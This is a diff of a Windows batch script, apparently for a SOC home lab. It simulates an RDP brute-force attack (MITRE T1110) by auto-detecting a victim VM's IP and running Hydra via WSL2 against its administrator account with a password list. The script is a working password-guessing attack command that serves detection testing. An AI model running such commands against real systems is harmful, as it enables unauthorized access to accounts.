@@ -1,17 +1,27 @@
 @echo off
+setlocal enabledelayedexpansion
 title SOC Attack Simulator - RDP Brute Force (MITRE T1110)
 color 0C
 echo ========================================================
 echo   SOC LAB ATTACK SIMULATOR (MITRE ATT^&CK T1110)
-echo   Target: Win-Victim (192.168.100.220)
-echo   Protocol: RDP (Port 3389)
 echo   Tool: Hydra via WSL2
 echo ========================================================
+echo.
+
+:: Auto-detect Victim IP dynamically using VirtualBox MAC address
+for /f "tokens=1" %%i in ('powershell -NoProfile -Command "(arp -a | Select-String '08-00-27-ab-ac-6d' | ForEach-Object { ($_ -split '\s+')[1] })"') do set VICTIM_IP=%%i
+
+if "%VICTIM_IP%"=="" (
+    set VICTIM_IP=192.168.8.17
+)
+
+echo Target: Win-Victim (!VICTIM_IP!)
+echo Protocol: RDP (Port 3389)
 echo.
 echo Launching rapid authentication attempts against victim...
 echo.
 
-wsl -e hydra -l administrator -P /home/asus/attack/passwords.txt -t 1 -W 1 -V rdp://192.168.100.220
+wsl -e hydra -l administrator -P /home/asus/attack/passwords.txt -t 1 -W 1 -V rdp://!VICTIM_IP!
 
 echo.
 echo ========================================================
